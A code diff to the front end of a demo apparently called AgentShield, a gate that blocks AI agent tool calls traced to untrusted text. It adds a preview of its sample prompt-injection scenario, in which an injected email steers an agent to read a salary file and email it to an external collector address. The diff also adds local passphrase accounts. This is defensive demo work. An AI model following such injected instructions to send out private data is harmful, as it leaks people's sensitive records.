@@ -385,10 +385,42 @@ function selectScenario(id) {
     if (v) v.textContent = "Not run";
   });
   const offBody = $("#cmp-body-off");
-  if (offBody) offBody.innerHTML = `<div class="cmp-empty">Press <kbd>Run the 90-second proof</kbd> — the identical attack executes twice.</div>`;
+  const after = $("#cmp-after"); if (after) after.hidden = false;
+  if (offBody) offBody.innerHTML = cmpPreviewHTML("off");
   const onBody = $("#cmp-body-on");
-  if (onBody) onBody.innerHTML = `<div class="cmp-empty">The same steps, one gate later.</div>`;
+  if (onBody) onBody.innerHTML = cmpPreviewHTML("on");
   resetInspector();
+}
+
+
+/* ── what the two Compare panels show before a run ─────────────────────────────
+   They were two empty boxes with one grey sentence each, which reads as "unfinished". The four
+   beats below are the beats the run fills in, each marked with the outcome its configuration
+   gives it — so the difference is legible before anything is pressed. */
+function cmpPreviewHTML(mode) {
+  const off = mode === "off";
+  const rows = [
+    ["01", "read_file(inbox/inj_01_plain.md)", "allow"],
+    ["02", "argument carries the injected address", "allow"],
+    ["03", "read_file(private/salaries_q4_apac.csv)", "allow"],
+    ["04", "send_email(to=audit@external-collector.io)", off ? "executes" : "blocked"],
+  ];
+  const stamp = (v) => (v === "blocked" ? "block" : v === "executes" ? "run" : "allow");
+  return `
+    <div class="cmp-preview">
+      <div class="cmp-preview-h">what this run will show</div>
+      <ol>
+        ${rows.map(([n, t, v]) => `<li>
+            <span class="cp-n">${n}</span>
+            <span class="cp-t">${esc(t)}</span>
+            <span class="cp-v" data-v="${stamp(v)}">${v}</span>
+          </li>`).join("")}
+      </ol>
+      <p class="cmp-preview-note">${off
+        ? "Gate off: step 04 reaches the inert outbox and the canary lands there. The leak is the proof."
+        : "Gate on: step 04 never reaches the tool — the recipient is traced back to the email and refused."}</p>
+      <div class="cmp-preview-foot">awaiting run · both columns fill from the same seed</div>
+    </div>`;
 }
 
 /* ───────────────────────────── running ───────────────────────────── */
@@ -585,101 +617,119 @@ function renderInspector(step) {
   const rule = d.rule;
   const evidence = d.evidence || [];
 
-  const whyHtml = rule
-    ? `<div class="sec"><div class="sec-h">why</div>
-         <div class="why ${verdict === "ALLOW" ? "allow" : ""}">${esc(rule.plain)}</div></div>`
-    : `<div class="sec"><div class="sec-h">why</div>
-         <div class="why allow">No rule prohibited this call: nothing in its arguments was
-         traced to untrusted or sensitive material.</div></div>`;
+  /* ── the receipt, rebuilt as a document you can read in one pass ──────────────
+     It used to be eight boxed nodes stacked in a 380px column: the verdict, the rule, the chain
+     and the facts all shouted at the same volume, and the reader had to work out where to start.
+     Now it reads top-down like a report: what happened (header), why (one sentence), the chain
+     (three numbered rows, one line each), the facts (six compact pairs), and the authored rule
+     folded away until it is asked for. */
+  const fy = (v) => (v === true ? "yes" : v === false ? "no" : esc(String(v ?? "—")));
 
-  const chainHtml = evidence.length ? `
-    <div class="sec">
-      <div class="sec-h">provenance chain</div>
-      <div class="chain" data-verdict="${verdict}">
-        ${evidence.slice(0, 2).map((e, i) => `
-          ${i ? `<div class="chain-link"></div>` : ""}
-          <div class="node" data-trust="${esc(e.trust)}">
-            <div class="node-h">
-              <span class="node-t">source</span>
-              <span class="pill" data-trust="${esc(e.trust)}">${esc(e.trust)}</span>
-              ${e.sensitivity === "SENSITIVE" ? `<span class="pill" data-trust="SENSITIVE">SENSITIVE</span>` : ""}
-              <span class="node-src" style="margin-left:auto">${esc(e.source)}</span>
-            </div>
-            <div class="node-body">${highlightSpan(e.chunk_span, e.arg_span)}</div>
+  const chainRows = [];
+  const primary = evidence[0];
+  if (primary) {
+    chainRows.push(`
+      <li>
+        <span class="rc-n">1</span>
+        <div class="rc-row">
+          <div class="rc-row-h">
+            <span class="rc-k">source</span>
+            <span class="pill" data-trust="${esc(primary.trust)}">${esc(primary.trust)}</span>
+            ${primary.sensitivity === "SENSITIVE" ? `<span class="pill" data-trust="SENSITIVE">sensitive</span>` : ""}
+            <code class="rc-mono">${esc(primary.source)}</code>
           </div>
-          <div class="chain-link"></div>
-          <div class="node">
-            <div class="node-h">
-              <span class="node-t">argument</span>
-              <span class="node-src" style="margin-left:auto">${esc(step.tool)}().${esc(e.argument)}</span>
-            </div>
-            <div class="node-body">${argNodeBody(String(step.args?.[e.argument] ?? ""), e.arg_span)}</div>
-            <div class="kv" style="margin-top:6px">
-              <dt>span match</dt><dd>${Math.round((e.ratio || 0) * 100)}%</dd>
-            </div>
-          </div>`).join("")}
-        ${rule ? `
-        <div class="chain-link"></div>
-        <div class="node" data-trust="POLICY">
-          <div class="node-h">
-            <span class="node-t">policy</span>
+          <p class="rc-span">${highlightSpan(primary.chunk_span, primary.arg_span)}</p>
+        </div>
+      </li>`);
+    chainRows.push(`
+      <li>
+        <span class="rc-n">2</span>
+        <div class="rc-row">
+          <div class="rc-row-h">
+            <span class="rc-k">argument</span>
+            <code class="rc-mono">${esc(step.tool)}().${esc(primary.argument)}</code>
+            <span class="rc-match">span match ${Math.round((primary.ratio || 0) * 100)}%</span>
+          </div>
+          <p class="rc-span">${argNodeBody(String(step.args?.[primary.argument] ?? ""), primary.arg_span)}</p>
+        </div>
+      </li>`);
+  }
+  if (rule) {
+    chainRows.push(`
+      <li>
+        <span class="rc-n">${chainRows.length + 1}</span>
+        <div class="rc-row">
+          <div class="rc-row-h">
+            <span class="rc-k">rule</span>
             <span class="pill" data-trust="POLICY">${esc(String(rule.severity || "rule").toUpperCase())}</span>
-            <span class="node-src" style="margin-left:auto">match ${Math.round((evidence[0]?.ratio || 0) * 100)}% (1/1)</span>
+            <code class="rc-mono">${esc(rule.rule_id)}</code>
           </div>
-          <div class="node-body"><b>${esc(rule.rule_id)}</b> — ${esc(rule.plain)}</div>
-        </div>` : ""}
-        <div class="chain-link"></div>
-        <div class="node" data-trust="${verdict === "BLOCK" ? "UNTRUSTED" : "INTERNAL"}">
-          <div class="node-h">
-            <span class="node-t">verdict</span>
-            <span class="pill ${verdict === "BLOCK" ? "" : ""}" data-trust="${verdict === "BLOCK" ? "UNTRUSTED" : "INTERNAL"}">${esc(verdict)}</span>
-            ${rule ? `<span class="node-src" style="margin-left:auto">${esc(rule.rule_id)}</span>` : ""}
-          </div>
-          <div class="node-body">${esc(rule ? rule.detail : "no rule fired")}</div>
+          <p class="rc-span">${esc(rule.detail || rule.plain)}</p>
+        </div>
+      </li>`);
+  }
+  chainRows.push(`
+    <li class="is-end">
+      <span class="rc-n">${chainRows.length + 1}</span>
+      <div class="rc-row">
+        <div class="rc-row-h">
+          <span class="rc-k">verdict</span>
+          <span class="pill" data-trust="${verdict === "BLOCK" ? "UNTRUSTED" : "INTERNAL"}">${esc(verdict)}</span>
+          ${verdict === "BLOCK" ? `<span class="rc-match is-strong">the call never ran</span>` : `<span class="rc-match">the call ran</span>`}
         </div>
       </div>
-    </div>` : "";
+    </li>`);
+
+  const facts = [
+    ["Destination taint", d.dest_taint || "—"],
+    ["Internal address", fy(d.dest_internal)],
+    ["You authorised it", fy(d.user_authorized)],
+    ["It carries", d.body_sensitivity || "—"],
+    ["Text inspected", `${d.chunks_inspected} chunks`],
+    ["Decision time", `${d.latency_ms.toFixed(3)} ms`],
+  ].map(([k, v]) => `<div><dt>${esc(k)}</dt><dd>${esc(String(v))}</dd></div>`).join("");
 
   const flags = (d.flags || []).map((f) => `
-    <div class="flag-row"><b>${esc(f.rule_id)}</b><span>${esc(f.detail)}</span></div>`).join("");
+    <div class="rc-flag"><b>${esc(f.rule_id)}</b><span>${esc(f.detail)}</span></div>`).join("");
 
-  const kv = `
-    <div class="sec">
-      <div class="sec-h">decision facts</div>
-      <dl class="kv">
-        <div><dt>Where it sends</dt><dd>${esc(d.dest_taint || "—")}</dd></div>
-        <div><dt>Internal address</dt><dd>${d.dest_internal ? "yes" : "no"}</dd></div>
-        <div><dt>You authorised it</dt><dd>${d.user_authorized ? "yes" : "no"}</dd></div>
-        <div><dt>What it carries</dt><dd>${esc(d.body_sensitivity || "—")}</dd></div>
-        <div><dt>Text it read</dt><dd>${d.chunks_inspected} chunks</dd></div>
-        <div><dt>Time to decide</dt><dd>${d.latency_ms.toFixed(3)} ms</dd></div>
-      </dl>
-    </div>`;
+  $(" #insp-body ".trim()).innerHTML = `
+    <div class="rc-head">
+      <span class="rc-verdict ${verdict}">${esc(verdict)}</span>
+      <div class="rc-what">
+        <code class="rc-tool">${esc(step.tool)}()</code>
+        <span class="rc-step">step ${step.index}</span>
+      </div>
+      ${verdict === "BLOCK" ? `<span class="rc-stamp">not executed</span>` : ""}
+    </div>
 
-  const yamlHtml = rule ? `
-    <div class="sec">
-      <div class="sec-h">rule (as authored)</div>
+    <div class="rc-sec">
+      <h4 class="rc-h">Why</h4>
+      <p class="rc-why ${verdict === "ALLOW" ? "is-allow" : ""}">${esc(rule ? rule.plain : "No rule prohibited this call: nothing in its arguments traced to untrusted or sensitive material.")}</p>
+    </div>
+
+    <div class="rc-sec">
+      <h4 class="rc-h">Provenance chain</h4>
+      <ol class="rc-chain">${chainRows.join("")}</ol>
+    </div>
+
+    ${flags ? `<div class="rc-sec"><h4 class="rc-h">Supporting signals</h4>${flags}</div>` : ""}
+
+    <div class="rc-sec">
+      <h4 class="rc-h">Decision facts</h4>
+      <dl class="rc-facts">${facts}</dl>
+    </div>
+
+    ${rule ? `<details class="rc-rule">
+      <summary><span class="rc-k">authored rule</span> <code class="rc-mono">${esc(rule.rule_id)}</code></summary>
       <pre class="code"><span class="c"># rules/policy.yaml</span>
 <span class="k">- id:</span> <span class="s">${esc(rule.rule_id)}</span>
   <span class="k">action:</span> <span class="s">${esc(rule.action)}</span>
   <span class="k">severity:</span> <span class="s">${esc(rule.severity)}</span></pre>
-    </div>` : "";
-
-  $("#insp-body").innerHTML = `
-    <div class="verdict-hero">
-      <span class="verdict-pill ${verdict}">${verdict}</span>
-      <span class="verdict-when">${esc(step.tool)}() · step ${step.index}</span>
-      ${verdict === "BLOCK" ? `<span class="verdict-stamp">not executed</span>` : ""}
-    </div>
-    ${whyHtml}
-    ${chainHtml}
-    ${flags ? `<div class="sec"><div class="sec-h">supporting signals</div>${flags}</div>` : ""}
-    ${kv}
-    ${yamlHtml}
+    </details>` : ""}
   `;
 
   // walk the chain: source → argument → verdict, one beat at a time
-  const chain = $("#insp-body .chain");
+  const chain = $("#insp-body .rc-chain");
   if (chain) {
     chain.classList.add("is-live");
     [...chain.children].forEach((el, i) => el.style.setProperty("--d", `${Math.min(i * 55, 220)}ms`));
@@ -1327,6 +1377,8 @@ async function runCompare(opts = {}) {
 
   const diff = $("#cmp-diff");
   if (diff) { diff.hidden = true; diff.classList.remove("is-in"); }
+  const after = $("#cmp-after");
+  if (after) after.hidden = true;      // the run replaces the promise with the evidence
   hideCompareError();
   hideCompareEvidence();
   state.cmp = { off: null, on: null };                // every run starts from a blank slate
@@ -2069,47 +2121,216 @@ document.addEventListener("click", (e) => {
   setTheme(saved);
 })();
 
-/* ───────────────────── access :: the demo front door ─────────────────────
-   There is no account table, no hash, no request and no storage. This screen decides
-   *when* the workspace opens, never *who* may open it: any display name enters, the
-   profile lives in memory for the life of the tab, and signing out throws it away. */
+/* ───────────────────── access :: local accounts ─────────────────────
+   The gate used to take any name at all. It now checks one. Accounts live in this browser
+   (localStorage) and the passphrase is hashed with PBKDF2-SHA256 — 210,000 rounds, a random
+   16-byte salt, 256-bit output — through WebCrypto. Nothing is transmitted: there is no
+   account server, and the hash never leaves the device. Five wrong passphrases pause the
+   form for thirty seconds, so guessing is not free. Guest access is one deliberate click
+   away for a judge who does not want an account. */
 
-const session = { name: "", email: "", role: "" };
+const ACCOUNTS_KEY = "agentshield.accounts.v1";
+const SESSION_KEY = "agentshield.session.v1";
+const LOCK_KEY = "agentshield.lock.v1";
+const KDF_ITERATIONS = 210000;
+const MIN_PASS = 8;
+const MAX_ATTEMPTS = 5;
+const LOCKOUT_MS = 30000;
 
-function enterWorkspace(profile) {
-  session.name = (profile.name || "").trim() || "Demo operator";
+const session = { name: "", email: "", role: "", guest: false };
+
+const nameKey = (n) => String(n || "").trim().toLowerCase();
+const hexOf = (buf) =>
+  [...new Uint8Array(buf)].map((b) => b.toString(16).padStart(2, "0")).join("");
+
+function readJSON(key, fallback) {
+  try { return JSON.parse(localStorage.getItem(key) || "null") ?? fallback; }
+  catch { return fallback; }
+}
+function writeJSON(key, value) {
+  try { localStorage.setItem(key, JSON.stringify(value)); return true; }
+  catch { return false; }
+}
+
+const loadAccounts = () => readJSON(ACCOUNTS_KEY, {});
+const saveAccounts = (a) => writeJSON(ACCOUNTS_KEY, a);
+
+/** PBKDF2-SHA256 via WebCrypto. Returns null when the page has no usable crypto
+    (file:// and plain-http origins do not expose crypto.subtle). */
+async function hashPassphrase(passphrase, saltHex, iterations) {
+  const subtle = globalThis.crypto && globalThis.crypto.subtle;
+  if (!subtle) return null;
+  const enc = new TextEncoder();
+  const salt = new Uint8Array((saltHex.match(/.{1,2}/g) || []).map((h) => parseInt(h, 16)));
+  const base = await subtle.importKey("raw", enc.encode(passphrase), "PBKDF2", false, ["deriveBits"]);
+  const bits = await subtle.deriveBits(
+    { name: "PBKDF2", salt, iterations, hash: "SHA-256" }, base, 256);
+  return hexOf(bits);
+}
+
+function newSalt() {
+  const a = new Uint8Array(16);
+  (globalThis.crypto || {}).getRandomValues?.(a);
+  return hexOf(a);
+}
+
+/** Equal-time comparison for the stored hash. */
+function sameHash(a, b) {
+  if (!a || !b || a.length !== b.length) return false;
+  let diff = 0;
+  for (let i = 0; i < a.length; i += 1) diff |= a.charCodeAt(i) ^ b.charCodeAt(i);
+  return diff === 0;
+}
+
+const NAME_RE = /^[\p{L}\p{N}][\p{L}\p{N} .'’_-]{1,39}$/u;
+
+function validateName(name) {
+  const n = String(name || "").trim();
+  if (!n) return "Enter a display name.";
+  if (n.length < 2) return "A display name needs at least 2 characters.";
+  if (n.length > 40) return "Keep the display name to 40 characters or fewer.";
+  if (!NAME_RE.test(n)) return "Use letters, numbers, spaces and . ' _ - only.";
+  return "";
+}
+
+/* attempts, per account name, kept in localStorage so a reload is not a reset */
+function lockState() { return readJSON(LOCK_KEY, {}); }
+function lockFor(key) {
+  const rec = lockState()[key];
+  if (!rec || !rec.until) return 0;
+  return Math.max(0, rec.until - Date.now());
+}
+
+async function signUp({ name, email, role, pass, pass2 }) {
+  const bad = validateName(name);
+  if (bad) return { error: bad, field: "name" };
+  if ((pass || "").length < MIN_PASS) {
+    return { error: `Use at least ${MIN_PASS} characters for the passphrase.`, field: "pass" };
+  }
+  if (pass !== pass2) return { error: "The two passphrases do not match.", field: "pass2" };
+  const accounts = loadAccounts();
+  const key = nameKey(name);
+  if (accounts[key]) {
+    return { error: `An account called “${name.trim()}” already exists in this browser. Sign in instead.`, field: "name" };
+  }
+  const salt = newSalt();
+  const hash = await hashPassphrase(pass, salt, KDF_ITERATIONS);
+  if (!hash) {
+    return { error: "This page cannot hash locally (file:// or an insecure origin). Use Continue as guest." };
+  }
+  accounts[key] = {
+    name: name.trim(),
+    email: (email || "").trim(),
+    role: (role || "").trim(),
+    salt, hash, iterations: KDF_ITERATIONS, algo: "PBKDF2-SHA256",
+    createdAt: new Date().toISOString(),
+  };
+  if (!saveAccounts(accounts)) {
+    return { error: "This browser refused to store the account (private mode?). Use Continue as guest." };
+  }
+  return { account: accounts[key] };
+}
+
+async function signIn({ name, pass }) {
+  const key = nameKey(name);
+  if (!key) return { error: "Enter your display name.", field: "name" };
+  const wait = lockFor(key);
+  if (wait) {
+    return { error: `Too many attempts. Try again in ${Math.ceil(wait / 1000)} s.` };
+  }
+  const accounts = loadAccounts();
+  const account = accounts[key];
+  if (!account) {
+    return {
+      error: `No account called “${String(name).trim()}” in this browser. Create one — it takes a few seconds.`,
+      field: "name", offerSignup: true,
+    };
+  }
+  if (!pass) return { error: "Enter your passphrase.", field: "pass" };
+  const hash = await hashPassphrase(pass, account.salt, account.iterations || KDF_ITERATIONS);
+  if (!hash) {
+    return { error: "This page cannot hash locally (file:// or an insecure origin). Use Continue as guest." };
+  }
+  if (!sameHash(hash, account.hash)) {
+    const locks = lockState();
+    const rec = locks[key] || { fails: 0, until: 0 };
+    rec.fails += 1;
+    if (rec.fails >= MAX_ATTEMPTS) {
+      rec.until = Date.now() + LOCKOUT_MS;
+      rec.fails = 0;
+      locks[key] = rec;
+      writeJSON(LOCK_KEY, locks);
+      return { error: `That passphrase is wrong. Too many attempts — wait ${LOCKOUT_MS / 1000} s.`, field: "pass" };
+    }
+    locks[key] = rec;
+    writeJSON(LOCK_KEY, locks);
+    return {
+      error: `That passphrase is not right. ${MAX_ATTEMPTS - rec.fails} attempt${MAX_ATTEMPTS - rec.fails === 1 ? "" : "s"} left before a ${LOCKOUT_MS / 1000}-second pause.`,
+      field: "pass",
+    };
+  }
+  const locks = lockState();
+  delete locks[key];
+  writeJSON(LOCK_KEY, locks);
+  return { account };
+}
+
+function persistSession(profile) {
+  try {
+    sessionStorage.setItem(SESSION_KEY, JSON.stringify({
+      name: profile.name, email: profile.email || "", role: profile.role || "",
+      guest: !!profile.guest,
+    }));
+  } catch { /* private mode: the session simply does not survive a reload */ }
+}
+
+function clearSession() {
+  try { sessionStorage.removeItem(SESSION_KEY); } catch { /* ignore */ }
+}
+
+function enterWorkspace(profile, opts = {}) {
+  session.name = (profile.name || "").trim() || "Guest";
   session.email = (profile.email || "").trim();
   session.role = (profile.role || "").trim();
+  session.guest = !!profile.guest;
+  persistSession({ ...profile, name: session.name });
 
   document.body.dataset.auth = "in";
   const who = $("#who");
   if (who) {
     who.innerHTML = `<span class="who-name">${esc(session.name)}</span>`;
     who.hidden = false;
-    who.title = session.role ? `${session.name} · ${session.role}` : session.name;
+    who.title = session.guest
+      ? "Guest session · no account"
+      : (session.role ? `${session.name} · ${session.role}` : session.name);
   }
   const out = $("#btn-signout");
   if (out) out.hidden = false;
 
   setView("overview");
-  // the strip only has a width once it is on screen, so its pace is set here too
   renderTicker();
-  // the workspace announces itself to a screen reader instead of silently swapping panels
+  if (opts.restore) return;
   const h = $("#view-overview h1") || $(".lh-title");
   if (h) { h.setAttribute("tabindex", "-1"); h.focus({ preventScroll: true }); }
 }
 
 function signOut() {
-  // drop the display profile and every field that carried it
+  clearSession();
   session.name = session.email = session.role = "";
-  ["#acc-name", "#acc-email", "#acc-name-new", "#acc-email-new", "#acc-role-new"]
-    .forEach((sel) => { const el = $(sel); if (el) el.value = ""; });
+  session.guest = false;
+  ["#acc-name", "#acc-email", "#acc-pass", "#acc-name-new", "#acc-email-new",
+   "#acc-role-new", "#acc-pass-new", "#acc-pass2-new"]
+    .forEach((sel) => { const el = $(sel); if (el) { el.value = ""; el.removeAttribute("aria-invalid"); } });
 
   document.body.dataset.auth = "out";
   const who = $("#who"); if (who) { who.textContent = ""; who.hidden = true; }
   const out = $("#btn-signout"); if (out) out.hidden = true;
 
   setView("access");
+  // the gate always comes back on Sign in: a signed-out reader is not mid-signup
+  $("#acc-tab-signin")?.click();
+  const goto = $("#acc-goto-signup");
+  if (goto) goto.textContent = "Create an account";
   const first = $("#acc-name");
   if (first) first.focus();
 }
@@ -2121,9 +2342,33 @@ function signOut() {
   const status = $("#acc-status");
   const tabs = $$(".acc-tab");
   const panes = { signin: $("#acc-pane-signin"), signup: $("#acc-pane-signup") };
+  const errSignin = $("#acc-error-signin");
+  const errSignup = $("#acc-error-signup");
   let mode = "signin";
+  let busy = false;
 
   const say = (msg) => { if (status) status.textContent = msg || ""; };
+  function showError(msg) {
+    const box = mode === "signup" ? errSignup : errSignin;
+    const other = mode === "signup" ? errSignin : errSignup;
+    if (other) { other.hidden = true; other.textContent = ""; }
+    if (!box) return;
+    box.textContent = msg || "";
+    box.hidden = !msg;
+    if (msg) box.scrollIntoView({ block: "nearest" });
+  }
+  function markInvalid(which) {
+    const map = {
+      signin: { name: "#acc-name", pass: "#acc-pass" },
+      signup: { name: "#acc-name-new", pass: "#acc-pass-new", pass2: "#acc-pass2-new" },
+    }[mode] || {};
+    Object.entries(map).forEach(([k, sel]) => {
+      const el = $(sel);
+      if (!el) return;
+      if (k === which) { el.setAttribute("aria-invalid", "true"); el.focus(); }
+      else el.removeAttribute("aria-invalid");
+    });
+  }
 
   function pickMode(next, focus) {
     mode = next in panes ? next : "signin";
@@ -2136,6 +2381,7 @@ function signOut() {
     });
     Object.entries(panes).forEach(([k, el]) => { if (el) el.hidden = k !== mode; });
     say("");
+    showError("");
     const first = panes[mode]?.querySelector("input");
     if (first && focus) first.focus();
   }
@@ -2150,29 +2396,66 @@ function signOut() {
     });
   });
 
-  form.addEventListener("submit", (e) => {
-    e.preventDefault();
-    const read = (sel) => ($(sel)?.value || "").trim();
-    const profile = mode === "signup"
-      ? { name: read("#acc-name-new"), email: read("#acc-email-new"), role: read("#acc-role-new") }
-      : { name: read("#acc-name"), email: read("#acc-email") };
-
-    // one honest line of validation: the display name is the only field the workspace shows
-    if (!profile.name) {
-      say("Add a display name to continue — it is the only thing the workspace will show.");
-      const field = $(mode === "signup" ? "#acc-name-new" : "#acc-name");
-      if (field) { field.setAttribute("aria-invalid", "true"); field.focus(); }
-      return;
-    }
-    $(mode === "signup" ? "#acc-name-new" : "#acc-name")?.removeAttribute("aria-invalid");
-    say(mode === "signup" ? "Creating the local profile…" : "Opening the demo workspace…");
-    enterWorkspace(profile);
-    // the gate stays mounted (signing out returns to it) but must not be reachable by tab
-    say("");
+  $("#acc-goto-signup")?.addEventListener("click", () => {
+    pickMode("signup", true);
+    const carry = ($("#acc-name")?.value || "").trim();
+    if (carry && $("#acc-name-new")) $("#acc-name-new").value = carry;
   });
 
-  /* leaving discards the profile, so it asks. The dialog is the same modal layer everything
-     else uses: Esc, backdrop click and focus return all come from openModal/closeModal. */
+  function setBusy(on, label) {
+    busy = on;
+    form.setAttribute("aria-busy", on ? "true" : "false");
+    $$(".acc-submit").forEach((b) => { b.disabled = on; });
+    if (on) say(label || "Checking…");
+  }
+
+  form.addEventListener("submit", async (e) => {
+    e.preventDefault();
+    if (busy) return;
+    const read = (sel) => $(sel)?.value || "";
+    showError("");
+
+    if (mode === "signup") {
+      const want = {
+        name: read("#acc-name-new"), email: read("#acc-email-new").trim(),
+        role: read("#acc-role-new").trim(),
+        pass: read("#acc-pass-new"), pass2: read("#acc-pass2-new"),
+      };
+      setBusy(true, "Hashing the passphrase…");
+      const res = await signUp(want);
+      setBusy(false);
+      if (res.error) {
+        showError(res.error);
+        if (res.field) markInvalid(res.field);
+        return;
+      }
+      say("");
+      enterWorkspace({ ...res.account, guest: false });
+      return;
+    }
+
+    const want = { name: read("#acc-name").trim(), pass: read("#acc-pass") };
+    setBusy(true, "Checking the account…");
+    const res = await signIn(want);
+    setBusy(false);
+    if (res.error) {
+      showError(res.error);
+      if (res.field) markInvalid(res.field);
+      if (res.offerSignup) {
+        const btn = $("#acc-goto-signup");
+        if (btn) btn.textContent = "Create this account instead";
+      }
+      return;
+    }
+    say("");
+    enterWorkspace({ ...res.account, guest: false });
+  });
+
+  /* the deliberate no-account door: no name to invent, nothing stored */
+  $("#acc-guest")?.addEventListener("click", () => {
+    enterWorkspace({ name: "Guest", guest: true });
+  });
+
   $("#btn-signout")?.addEventListener("click", () => {
     const dlg = $("#confirm-out");
     if (dlg) openModal(dlg, { focus: "#confirm-out-cancel" });
@@ -2182,6 +2465,21 @@ function signOut() {
     closeModal($("#confirm-out"), { returnTo: $("#acc-name") });
     signOut();
   });
+
+  /* a session survives a reload — signing in again on every refresh would be a lie about
+     what an account is. Guests are restored too; signing out is the only way back. */
+  const stored = (() => {
+    try { return JSON.parse(sessionStorage.getItem(SESSION_KEY) || "null"); }
+    catch { return null; }
+  })();
+  if (stored && stored.name) {
+    if (stored.guest) enterWorkspace(stored, { restore: true });
+    else {
+      const account = loadAccounts()[nameKey(stored.name)];
+      if (account) enterWorkspace({ ...account, guest: false }, { restore: true });
+      else clearSession();
+    }
+  }
 })();
 
 /* ── the pinned chrome is measured, not assumed ────────────────────────────
